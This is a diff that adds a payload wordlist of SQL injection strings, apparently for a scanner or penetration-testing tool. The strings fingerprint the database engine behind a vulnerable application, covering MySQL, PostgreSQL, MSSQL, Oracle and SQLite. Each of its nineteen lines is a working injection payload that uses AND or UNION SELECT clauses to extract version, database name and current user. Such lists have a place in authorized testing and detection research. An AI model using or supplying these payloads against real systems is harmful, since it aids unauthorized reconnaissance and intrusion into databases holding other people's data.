@@ -1,0 +1,20 @@
+# Database Fingerprinting Payloads
+# Format: DBMS_NAME|PAYLOAD
+MySQL|' AND VERSION()--
+MySQL|' AND DATABASE()--
+MySQL|' AND USER()--
+MySQL|' UNION SELECT VERSION()--
+MySQL|' UNION SELECT database()--
+PostgreSQL|' AND version()--
+PostgreSQL|' AND current_database()--
+PostgreSQL|' AND current_user--
+PostgreSQL|' UNION SELECT version()--
+MSSQL|' AND @@version--
+MSSQL|' AND DB_NAME()--
+MSSQL|' AND USER_NAME()--
+MSSQL|' UNION SELECT @@version--
+Oracle|' AND (SELECT banner FROM v$version WHERE ROWNUM=1)--
+Oracle|' AND (SELECT global_name FROM global_name)--
+Oracle|' UNION SELECT banner FROM v$version--
+SQLite|' AND sqlite_version()--
+SQLite|' UNION SELECT sqlite_version()--
